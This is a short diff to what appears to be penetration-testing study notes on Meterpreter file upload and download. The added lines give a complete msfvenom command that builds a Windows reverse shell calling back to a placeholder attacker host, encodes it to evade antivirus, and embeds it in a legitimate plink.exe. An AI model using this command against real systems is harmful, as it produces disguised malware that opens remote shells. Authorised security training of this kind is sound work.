@@ -31,3 +31,7 @@ For Linux
 ## Upload and download
 * Must use `\\`: `meterpreter > upload /usr/share/windows-binaries/nc.exe c:\\Users\\Offsec`
 * Can use double quote or `\\`: `download "c:\Windows\system32\calc.exe" /tmp/calc.exe`
+
+## Inject a payload into an existing PE executable
+To avoid AV detection
+* `msfvenom -p windows/shell_reverse_tcp LHOST=attacker-ip LPORT=4444 -f exe -e x86/shikata_ga_nai -i 9 -x /usr/share/windows-binaries/plink.exe -o shell_reverse_msf_encoded_embedded.exe`
